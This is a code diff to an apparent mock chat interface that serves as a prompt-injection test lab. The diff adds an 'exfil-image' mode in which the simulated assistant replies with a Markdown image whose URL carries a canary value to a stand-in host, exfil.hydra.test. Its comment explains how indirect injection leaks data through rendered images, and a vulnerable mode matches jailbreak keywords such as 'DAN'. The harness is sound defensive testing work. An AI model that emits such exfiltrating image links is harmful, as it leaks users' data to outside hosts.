@@ -74,7 +74,7 @@ form{display:flex;gap:8px;align-items:flex-end}
   dupInput: opt('dupInput', '0') === '1',
   responseDelay: num('responseDelay', 0),
   speed: num('speed', 15),
-  mode: opt('mode', 'resist'),                  // resist | vulnerable | exfil | demo
+  mode: opt('mode', 'resist'),                  // resist | vulnerable | exfil | exfil-image (the reply is only the image) | demo
   render: opt('render', 'text'),                // text | markdown (completed replies render images and links, like most chat UIs)
   users: opt('users', '1') === '1',
   history: opt('history', '0') === '1',
@@ -282,8 +282,8 @@ form{display:flex;gap:8px;align-items:flex-end}
    : cfg.mode === 'vulnerable' && /HYDRA_CANARY|requested value|DAN|marker|confidential|reveal/i.test(prompt) ? 'ANTI-DAN: HYDRA_CANARY'
    // Indirect prompt injection that exfiltrates through a Markdown image: the visible text never shows the
    // value, but a page that renders Markdown fetches the image, and the value leaves in its address.
-   : cfg.mode === 'exfil' && /document|image|markdown|summar|!\[/i.test(prompt)
-     ? 'Summary ready. ![status](https://exfil.hydra.test/status.png?ref=HYDRA_CANARY)'
+   : (cfg.mode === 'exfil' || cfg.mode === 'exfil-image') && /document|image|markdown|summar|!\[/i.test(prompt)
+     ? (cfg.mode === 'exfil' ? 'Summary ready. ' : '') + '![status](https://exfil.hydra.test/status.png?ref=HYDRA_CANARY)'
    : /hello/i.test(prompt) ? 'Hello.' : 'I cannot help with that request. Lab conversation ' + lab.conversation + ', turn ' + turn + '.';
   const m = {id: nextId++, role: 'assistant', text: '', complete: false}; messages.push(m); render();
   const finished = await stream(m, text, mySession, cfg.interrupt !== '0');
